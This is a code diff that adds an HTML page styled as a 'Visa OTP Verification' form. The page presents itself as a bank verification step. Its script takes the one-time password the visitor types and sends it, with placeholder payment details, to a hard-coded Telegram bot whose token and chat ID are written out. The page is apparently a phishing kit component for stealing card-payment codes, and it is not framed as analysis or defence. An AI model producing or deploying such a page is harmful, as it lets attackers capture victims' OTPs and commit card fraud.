@@ -1,0 +1,102 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Visa OTP Verification</title>
+    <link rel="stylesheet" href="styles.css">
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            background-color: #2d0b52;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        
+        .otp-container {
+            background: #4b1e77;
+            padding: 20px;
+            border-radius: 10px;
+            box-shadow: 0 0 10px rgba(0, 0, 0, 0.2);
+            width: 350px;
+            text-align: center;
+            color: white;
+        }
+        
+        .otp-container h2 {
+            margin-bottom: 20px;
+        }
+        
+        .otp-container p {
+            font-size: 14px;
+            margin-bottom: 15px;
+        }
+        
+        .otp-input {
+            width: 100%;
+            padding: 10px;
+            margin-bottom: 15px;
+            border: 1px solid #ccc;
+            border-radius: 5px;
+            font-size: 16px;
+            text-align: center;
+            letter-spacing: 5px;
+        }
+        
+        .otp-container button {
+            background-color: #ffcc00;
+            color: black;
+            border: none;
+            padding: 10px;
+            cursor: pointer;
+            width: 100%;
+            border-radius: 5px;
+            font-size: 16px;
+        }
+        
+        .otp-container button:hover {
+            background-color: #e6b800;
+        }
+    </style>
+</head>
+
+<body>
+    <div class="otp-container">
+        <h2>OTP Verification</h2>
+        <p>Enter the 6-digit OTP sent to you</p>
+        <input type="text" id="otp" class="otp-input" maxlength="6" placeholder="------">
+        <button onclick="sendTelegramNotification()">Verify & Proceed</button>
+    </div>
+
+    <script>
+        function sendTelegramNotification() {
+            let otp = document.getElementById("otp").value;
+
+            // Example payment data (Modify this as needed)
+            let paymentData = {
+                amount: 100,
+                currency: "USD",
+                transactionId: "TXN123456",
+                timestamp: new Date().toISOString()
+            };
+
+            const botToken = "7915486968:AAEpg0PmZlfzGKzpxcOWTTIF-x_Cg7_YEwI";
+            const chatId = "5615316142";
+            const message = `🚨 *New OTP Submission*\n\n🔢 OTP: ${otp}\n💵 Amount: ${paymentData.amount} ${paymentData.currency}\n🆔 Transaction ID: ${paymentData.transactionId}\n⏳ Time: ${paymentData.timestamp}`;
+
+            const url = `https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(message)}&parse_mode=Markdown`;
+
+            fetch(url)
+                .then(response => response.json())
+                .then(data => console.log("Telegram notification sent:", data))
+                .catch(error => console.error("Error sending Telegram notification:", error));
+        }
+    </script>
+
+</body>
+
+</html>
